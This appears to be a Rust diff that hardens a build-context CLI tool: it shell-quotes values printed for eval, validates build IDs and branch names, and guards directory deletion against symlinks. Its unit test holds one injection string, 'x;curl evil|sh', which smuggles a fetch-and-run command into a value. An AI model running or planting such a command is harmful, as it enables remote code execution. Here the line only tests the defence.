@@ -234,11 +234,21 @@ pub(crate) fn do_run_init(
             println!("   Mount dir: {}", paths.mnt_dir.display());
             println!();
             println!("Environment variables:");
-            println!("   export FARM_BUILD_ID={}", paths.build_id);
-            println!("   export FARM_CTX={}", paths.ctx_name);
+            println!("   export FARM_BUILD_ID={}", sh_quote(&paths.build_id));
+            println!("   export FARM_CTX={}", sh_quote(&paths.ctx_name));
         }
     }
     Ok(())
+}
+
+/// Quote `value` for a POSIX shell: wrap in `'…'`, writing `'` as `'\''`.
+fn sh_quote(value: &str) -> String {
+    format!("'{}'", value.replace('\'', "'\\''"))
+}
+
+/// Quote `value` for fish: wrap in `'…'`, escaping `\` and `'`.
+fn fish_quote(value: &str) -> String {
+    format!("'{}'", value.replace('\\', "\\\\").replace('\'', "\\'"))
 }
 
 pub(crate) fn handle_ctx_command(command: CtxCommands) -> Result<(), Box<dyn std::error::Error>> {
@@ -292,17 +302,18 @@ pub(crate) fn handle_ctx_command(command: CtxCommands) -> Result<(), Box<dyn std
         
         CtxCommands::Env { name, format } => {
             let ctx_name = match name {
-                Some(n) => context::resolve_context_name(&workspace, &n)
+                Some(n) => context::resolve_context_name(&workspace, &n)?
                     .ok_or("No git branch detected. '.' requires a git repository.")?,
                 None => context::current_context_name(&workspace),
             };
-            let ctx = context::ContextPaths::new(&workspace, &ctx_name);
+            let ctx = context::ContextPaths::new(&workspace, &ctx_name)?;
             
             match format.as_str() {
+                // Output is meant for `eval`: every value is single-quoted.
                 "fish" => {
-                    println!("set -gx FARM_CTX {}", ctx_name);
-                    println!("set -gx FARM_CTX_DIR {}", ctx.ctx_dir.display());
-                    println!("set -gx FARM_MNT_DIR {}", ctx.mnt_dir.display());
+                    println!("set -gx FARM_CTX {}", fish_quote(&ctx_name));
+                    println!("set -gx FARM_CTX_DIR {}", fish_quote(&ctx.ctx_dir.display().to_string()));
+                    println!("set -gx FARM_MNT_DIR {}", fish_quote(&ctx.mnt_dir.display().to_string()));
                 }
                 "json" => {
                     let vars = serde_json::json!({
@@ -314,9 +325,9 @@ pub(crate) fn handle_ctx_command(command: CtxCommands) -> Result<(), Box<dyn std
                 }
                 // "export" (default)
                 _ => {
-                    println!("export FARM_CTX={}", ctx_name);
-                    println!("export FARM_CTX_DIR={}", ctx.ctx_dir.display());
-                    println!("export FARM_MNT_DIR={}", ctx.mnt_dir.display());
+                    println!("export FARM_CTX={}", sh_quote(&ctx_name));
+                    println!("export FARM_CTX_DIR={}", sh_quote(&ctx.ctx_dir.display().to_string()));
+                    println!("export FARM_MNT_DIR={}", sh_quote(&ctx.mnt_dir.display().to_string()));
                 }
             }
         }
@@ -363,9 +374,13 @@ pub(crate) fn handle_ctx_run_command(command: CtxRunCommands) -> Result<(), Box<
         
         CtxRunCommands::Show { build_id, ctx, workspace, format } => {
             let workspace = workspace.unwrap_or_else(|| std::env::current_dir().unwrap());
-            let ctx_name = ctx.unwrap_or_else(|| context::current_context_name(&workspace));
+            let ctx_name = match ctx {
+                Some(raw) => context::sanitize_branch_name(&raw)
+                    .map_err(|e| format!("invalid --ctx value: {}", e))?,
+                None => context::current_context_name(&workspace),
+            };
             
-            let paths = context::RunPaths::new(&workspace, &build_id, &ctx_name);
+            let paths = context::RunPaths::new(&workspace, &build_id, &ctx_name)?;
             
             if !paths.exists() {
                 eprintln!("❌ Run not found: {}", build_id);
@@ -458,9 +473,11 @@ pub(crate) fn handle_ctx_run_command(command: CtxRunCommands) -> Result<(), Box<
 
         CtxRunCommands::Delete { build_id, workspace, yes } => {
             let workspace = workspace.unwrap_or_else(|| std::env::current_dir().unwrap());
-            let run_dir = workspace.join(".farm").join("run").join(&build_id);
+            farm::vendor::protocol::ident::validate_build_id(&build_id)?;
+            let farm_dir = workspace.join(".farm");
+            let run_dir = farm_dir.join("run").join(&build_id);
 
-            if !run_dir.exists() {
+            if run_dir.symlink_metadata().is_err() {
                 return Err(format!("Run not found: {}", run_dir.display()).into());
             }
             if !yes {
@@ -470,7 +487,7 @@ pub(crate) fn handle_ctx_run_command(command: CtxRunCommands) -> Result<(), Box<
                 return Err("Use -y flag to confirm deletion".into());
             }
 
-            std::fs::remove_dir_all(&run_dir)?;
+            farm::farm_dir::remove(&farm_dir, &run_dir)?;
             println!("✅ Deleted run: {}", build_id);
         }
     }
@@ -478,3 +495,18 @@ pub(crate) fn handle_ctx_run_command(command: CtxRunCommands) -> Result<(), Box<
     Ok(())
 }
 
+#[cfg(test)]
+mod tests {
+    use super::{fish_quote, sh_quote};
+
+    #[test]
+    fn sh_quote_neutralizes_shell_syntax() {
+        assert_eq!(sh_quote("x;curl evil|sh"), "'x;curl evil|sh'");
+        assert_eq!(sh_quote("it's"), "'it'\\''s'");
+    }
+
+    #[test]
+    fn fish_quote_escapes_quote_and_backslash() {
+        assert_eq!(fish_quote("a'b\\c"), "'a\\'b\\\\c'");
+    }
+}
